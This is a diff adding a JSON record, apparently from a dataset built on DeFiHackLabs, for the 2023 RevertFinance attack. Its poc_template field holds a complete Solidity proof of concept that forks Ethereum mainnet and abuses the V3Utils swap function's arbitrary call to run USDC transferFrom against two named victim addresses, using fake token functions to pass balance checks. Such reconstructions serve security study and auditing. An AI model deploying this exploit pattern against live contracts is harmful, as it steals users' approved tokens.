@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20230201_revertfinanc",
+  "slug": "revertfinance_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "RevertFinance",
+  "attack_date": "2023-02-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "RevertFinance - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://mirror.xyz/revertfinance.eth/3sdpQ3v9vEKiOjaHXUi3TdEfhleAXXlAEWeODrRHJtU\n// @TX\n// https://etherscan.io/tx/0xdaccbc437cb07427394704fbcc8366589ffccf974ec6524f3483844b043f31d5\n\ninterface V3Utils {\n    struct SwapParams {\n        address tokenIn;\n        address tokenOut;\n        uint256 amountIn;\n        uint256 minAmountOut;\n        address recipient; // recipient of tokenOut and leftover tokenIn (if any leftover)\n        bytes swapData;\n        bool unwrap; // if tokenIn or tokenOut is WETH - unwrap\n    }\n\n    function swap(\n        SwapParams calldata params\n    ) external;\n}\n\ncontract ContractTest is Test {\n    V3Utils utils = V3Utils(0x531110418d8591C92e9cBBFC722Db8FFb604FAFD);\n    IERC20 USDC = IERC20(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);\n    address[] victims = [0x067D0F9089743271058D4Bf2a1a29f4E9C6fdd1b, 0x4107A0A4a50AC2c4cc8C5a3954Bc01ff134506b2];\n    uint256 counter;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 16_653_389);\n        cheats.label(address(utils), \"utils\");\n        cheats.label(address(USDC), \"USDC\");\n    }\n\n    function testExploit() external {\n        for (uint256 i; i < victims.length; ++i) {\n            uint256 transferAmount = USDC.balanceOf(victims[i]);\n            if (USDC.allowance(victims[i], address(utils)) < transferAmount) {\n                transferAmount = USDC.allowance(victims[i], address(utils));\n                if (transferAmount == 0) continue;\n            }\n            bytes memory data = abi.encodeWithSignature(\n                \"transferFrom(address,address,uint256)\", victims[i], address(this), transferAmount\n            );\n            bytes memory swapdata = abi.encode(address(USDC), address(this), data);\n            V3Utils.SwapParams memory params = V3Utils.SwapParams({\n                tokenIn: address(this),\n                tokenOut: address(this),\n                amountIn: 1,\n                minAmountOut: 0,\n                recipient: address(this),\n                swapData: swapdata,\n                unwrap: false\n            });\n            utils.swap(params);\n            counter--;\n        }\n\n        emit log_named_decimal_uint(\n            \"Attacker USDC balance after exploit\", USDC.balanceOf(address(this)), USDC.decimals()\n        );\n    }\n\n    function transferFrom(address from, address to, uint256 value) external returns (bool) {\n        counter++;\n        return true;\n    }\n\n    function approve(address spender, uint256 value) external returns (bool) {\n        return true;\n    }\n\n    function transfer(address to, uint256 value) external returns (bool) {\n        return true;\n    }\n\n    function balanceOf(\n        address owner\n    ) external view returns (uint256) {\n        if (counter == 1) return 1;\n        else return 0;\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-02/RevertFinance_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://mirror.xyz/revertfinance.eth/3sdpQ3v9vEKiOjaHXUi3TdEfhleAXXlAEWeODrRHJtU",
+      "https://etherscan.io/tx/0xdaccbc437cb07427394704fbcc8366589ffccf974ec6524f3483844b043f31d5"
+    ]
+  }
+}
